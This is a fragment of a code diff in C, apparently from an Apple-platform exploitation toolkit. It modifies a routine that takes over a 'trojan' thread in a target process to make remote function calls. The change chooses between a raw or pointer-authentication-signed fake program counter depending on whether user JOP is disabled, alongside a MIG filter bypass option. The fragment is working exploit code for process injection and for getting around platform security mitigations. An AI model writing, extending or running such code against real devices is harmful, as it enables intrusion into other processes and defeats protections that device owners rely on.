@@ -3851,8 +3851,12 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
             (unsigned long long)trojanMemTemp,
             (unsigned long long)g_RC_vmMap);
 
-    uint64_t remoteCrashSigned = remote_pac(g_RC_trojanThreadAddr, FAKE_PC_TROJAN, 0);
-    RC_DIAG("remote_pac(0x301,0)=0x%llx", (unsigned long long)remoteCrashSigned);
+    const bool jopDisabled = rc_thread_has_disabled_user_jop(g_RC_trojanThreadAddr);
+    uint64_t remoteCrashSigned = jopDisabled
+        ? FAKE_PC_TROJAN
+        : remote_pac(g_RC_trojanThreadAddr, FAKE_PC_TROJAN, 0);
+    RC_DIAG("start(%s)=0x%llx", jopDisabled ? "raw_0x301" : "pac_0x301",
+            (unsigned long long)remoteCrashSigned);
 
     RC_DIAG("bootstrap getpid begin");
     uint64_t bootstrapPid = do_remote_call_temp(100, "getpid", 0, 0, 0, 0, 0, 0, 0, 0);
@@ -3894,7 +3898,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         // unproven step: the remote_write into SB heap, the malloc/free of the
         // state buffer, and the ARM_THREAD_STATE64 count semantics.
         uint64_t startRoutine = remoteCrashSigned;
-        const char *startKind = "pac_0x301";
+        const char *startKind = jopDisabled ? "raw_0x301" : "pac_0x301";
         if (!startRoutine || startRoutine == (uint64_t)-1) {
             RC_DIAG("remote_pac(FAKE_PC_TROJAN) failed — cannot create call thread");
             fail_after_creator_park(RemoteCallInitFailurePthreadCreate, targetPid);
